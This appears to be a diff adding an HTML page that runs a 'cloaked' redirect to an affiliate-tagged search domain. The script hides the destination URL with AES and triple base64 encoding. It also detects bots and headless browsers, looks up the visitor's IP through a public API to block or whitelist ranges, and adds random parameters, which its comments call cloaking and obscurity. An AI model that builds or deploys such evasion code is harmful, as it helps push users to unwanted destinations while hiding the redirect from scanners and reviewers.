@@ -1,0 +1,239 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Encrypted Redirect (Advanced: AES + Triple Base64 + Time Token + Dynamic Session + Anti-bot)</title>
+
+<!-- CryptoJS Library -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.1.1/crypto-js.min.js"></script>
+
+<style>
+  body{font-family:Arial, sans-serif;padding:20px}
+  .challenge{display:flex;flex-direction:column;gap:10px;align-items:center;margin-top:30px}
+  button{padding:10px 18px;border-radius:6px;border:0;cursor:pointer}
+</style>
+
+<script>
+/* ==================== CONFIG ==================== */
+// MASTER KEY (change this to your secret)
+var MASTER_KEY = "AdeelMasterKey_ChangeMe!";
+
+// Whitelist / Blacklist example (if IP matches these prefixes, treat differently)
+var IP_WHITELIST_PREFIXES = ["127.", "192."]; // example: local/test
+var IP_BLOCK_PREFIXES = ["203."]; // example blocked ranges
+
+// Time token validity in seconds
+var TOKEN_VALIDITY_SECONDS = 5;
+
+/* ==================== HELPERS ==================== */
+function rand(n) {
+    var out = "";
+    var chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
+    for (var i = 0; i < n; i++) {
+        out += chars.charAt(Math.floor(Math.random() * chars.length));
+    }
+    return out;
+}
+
+function tripleBase64Encode(str){
+    return btoa(btoa(btoa(str)));
+}
+function tripleBase64Decode(str){
+    try{ return atob(atob(atob(str))); }catch(e){ return null; }
+}
+
+/* AES helper using CryptoJS with passphrase (produces ciphertext string)
+   We will use CryptoJS.AES.encrypt(text, passphrase).toString() and decrypt accordingly.
+*/
+
+function aesEncrypt(text, pass){
+    return CryptoJS.AES.encrypt(text, pass).toString();
+}
+function aesDecrypt(ciphertext, pass){
+    try{
+        var bytes = CryptoJS.AES.decrypt(ciphertext, pass);
+        var txt = bytes.toString(CryptoJS.enc.Utf8);
+        return txt || null;
+    }catch(e){ return null; }
+}
+
+/* ==================== STORED (MASTER-ENCRYPTED) PAYLOADS ==================== */
+// These should be AES-encrypted using MASTER_KEY and then triple-base64 encoded.
+// For convenience in this file we will create them at runtime using MASTER_KEY (so change MASTER_KEY before deployment)
+
+var RAW_MOBILE_URL = "https://search.docfast.xyz/?utm_source=Abas&utm_medium=DR1";
+var RAW_DESKTOP_URL = "https://search.docfast.xyz/?utm_source=Abas&utm_medium=DR1";
+
+// Create master-encrypted + triple-base64 strings (this simulates server-side pre-encryption)
+var MASTER_ENC_MOBILE = tripleBase64Encode( aesEncrypt(RAW_MOBILE_URL, MASTER_KEY) );
+var MASTER_ENC_DESKTOP = tripleBase64Encode( aesEncrypt(RAW_DESKTOP_URL, MASTER_KEY) );
+
+/* ==================== ENVIRONMENT / DETECTION ==================== */
+var ua = navigator.userAgent || '';
+var isMobile = /Android|iPhone|iPad|iPod|Mobile|Opera Mini|IEMobile|BlackBerry|Symbian|Nokia|webOS|Windows Phone|SamsungBrowser|MiuiBrowser/i.test(ua);
+
+function isLikelyBot(){
+    // Simple heuristics (client-side only)
+    if (navigator.webdriver) return true; // selenium/puppeteer
+    if (/HeadlessChrome|PhantomJS|SlimerJS|Selenium/i.test(ua)) return true;
+    if (navigator.languages === "" || !navigator.languages) return true;
+    // plugins length low often in headless
+    if (navigator.plugins && navigator.plugins.length === 0) return true;
+    return false;
+}
+
+/* ==================== SESSION KEY (dynamic per-load) ==================== */
+function deriveSessionKey(masterKey, sessionRand){
+    // derive a passphrase using SHA256 and take hex string
+    return CryptoJS.SHA256(masterKey + sessionRand).toString();
+}
+
+/* ==================== TIME TOKEN ==================== */
+function createTimeToken(sessionKey){
+    var ts = Math.floor(Date.now()/1000);
+    var payload = JSON.stringify({t: ts, r: rand(6)});
+    var enc = aesEncrypt(payload, sessionKey);
+    return btoa(enc); // base64 encode token
+}
+function validateTimeToken(tokenB64, sessionKey){
+    try{
+        var enc = atob(tokenB64);
+        var dec = aesDecrypt(enc, sessionKey);
+        if(!dec) return false;
+        var obj = JSON.parse(dec);
+        var ts = obj.t;
+        var now = Math.floor(Date.now()/1000);
+        return Math.abs(now - ts) <= TOKEN_VALIDITY_SECONDS;
+    }catch(e){return false;}
+}
+
+/* ==================== IP CHECK (best-effort) ==================== */
+function fetchIP(timeoutMs){
+    // Best-effort fetch IP from public API (may be blocked). Use timeout wrapper.
+    return new Promise(function(resolve){
+        var did = false;
+        var timer = setTimeout(function(){ if(!did){ did=true; resolve(null); } }, timeoutMs || 1800);
+        try{
+            fetch('https://api.ipify.org?format=json').then(function(r){ return r.json(); }).then(function(j){ if(!did){ did=true; clearTimeout(timer); resolve(j.ip); } }).catch(function(){ if(!did){ did=true; clearTimeout(timer); resolve(null); } });
+        }catch(e){ if(!did){ did=true; clearTimeout(timer); resolve(null); } }
+    });
+}
+
+function ipPrefixMatches(ip, prefixes){
+    if(!ip) return false;
+    for(var i=0;i<prefixes.length;i++){ if(ip.indexOf(prefixes[i])===0) return true; }
+    return false;
+}
+
+/* ==================== ANTI-BOT CHALLENGE UI ==================== */
+function showChallengeUI(onSuccess){
+    document.body.innerHTML = '';
+    var div = document.createElement('div');
+    div.className = 'challenge';
+    var h = document.createElement('h2'); h.innerText = 'Please confirm you are human';
+    var p = document.createElement('p'); p.innerText = 'Click the button below to continue to the destination.';
+    var btn = document.createElement('button'); btn.innerText = 'Continue';
+    btn.onclick = function(){ onSuccess(); };
+    div.appendChild(h); div.appendChild(p); div.appendChild(btn);
+    document.body.appendChild(div);
+}
+
+/* ==================== MAIN REDIRECT FLOW ==================== */
+async function mainFlow(){
+    // 1) Basic anti-bot heuristics
+    var suspectBot = isLikelyBot();
+
+    // 2) Attempt IP check (best-effort)
+    var ip = await fetchIP(1500); // 1.5s timeout
+    var ipWhitelisted = ipPrefixMatches(ip, IP_WHITELIST_PREFIXES);
+    var ipBlocked = ipPrefixMatches(ip, IP_BLOCK_PREFIXES);
+
+    if(ipBlocked){
+        // If blocked IP, do not redirect — show simple message
+        document.body.innerHTML = '<h2>Access Denied</h2><p>Your network appears restricted.</p>';
+        return;
+    }
+
+    // if it's likely a bot and not whitelisted, show challenge
+    if(suspectBot && !ipWhitelisted){
+        showChallengeUI(function(){ proceedRedirect(ip); });
+        return;
+    }
+
+    // else proceed
+    proceedRedirect(ip);
+}
+
+function proceedRedirect(ip){
+    // create per-load random
+    var sessionRand = rand(12);
+    var sessionKey = deriveSessionKey(MASTER_KEY, sessionRand);
+
+    // decrypt master payloads (simulate server-stored encrypted strings)
+    var masterMobile = tripleBase64Decode(MASTER_ENC_MOBILE);
+    var masterDesktop = tripleBase64Decode(MASTER_ENC_DESKTOP);
+    var mobilePlain = aesDecrypt(masterMobile, MASTER_KEY);
+    var desktopPlain = aesDecrypt(masterDesktop, MASTER_KEY);
+
+    if(!mobilePlain || !desktopPlain){
+        document.body.innerHTML = '<h2>Configuration error</h2><p>Unable to decrypt stored URLs. Check MASTER_KEY.</p>';
+        return;
+    }
+
+    // Now re-encrypt with sessionKey and add time token
+    var chosenRaw = (isMobile? mobilePlain : desktopPlain);
+
+    // Attach dynamic token param
+    var timeToken = createTimeToken(sessionKey);
+    var connector = chosenRaw.indexOf('?')===-1 ? '?' : '&';
+    var finalWithToken = chosenRaw + connector + '_t=' + encodeURIComponent(timeToken);
+
+    // For extra obscurity, re-encrypt with sessionKey and triple-base64 encode
+    var reEnc = aesEncrypt(finalWithToken, sessionKey);
+    var triple = tripleBase64Encode(reEnc);
+
+    // Immediately validate token before redirecting (demonstration)
+    // Decode back (in real flow you might keep it server-validated)
+    var decoded = tripleBase64Decode(triple);
+    var decryptedURL = aesDecrypt(decoded, sessionKey);
+
+    // Extract token from decryptedURL and validate
+    try{
+        var urlObj = new URL(decryptedURL);
+        var tokenParam = urlObj.searchParams.get('_t');
+        if(!tokenParam || !validateTimeToken(tokenParam, sessionKey)){
+            // token invalid (too old) — show challenge
+            showChallengeUI(function(){
+                // regenerate short-lived token and redirect
+                var newToken = createTimeToken(sessionKey);
+                var conn = chosenRaw.indexOf('?')===-1 ? '?' : '&';
+                window.location.href = chosenRaw + conn + '_t=' + encodeURIComponent(newToken) + '&r=' + rand(6);
+            });
+            return;
+        }
+    }catch(e){
+        // if URL parsing failed, fallback
+    }
+
+    // Optional: IP-based cloaking (example: if ipWhitelisted do direct, else add rand)
+    var suffix = '&' + rand(6);
+
+    // Final redirect
+    window.location.href = decryptedURL + suffix;
+}
+
+// Start
+window.addEventListener('load', function(){
+    // minor delay to allow IP fetch if needed
+    setTimeout(function(){ mainFlow(); }, 50);
+});
+
+</script>
+
+</head>
+<body>
+<h1>Advanced Encrypted Redirect — Active</h1>
+<p>If you are seeing this briefly, the script is preparing an encrypted, time-bound redirect. Change <code>MASTER_KEY</code> and IP lists in the top of the file before deployment.</p>
+</body>
+</html>
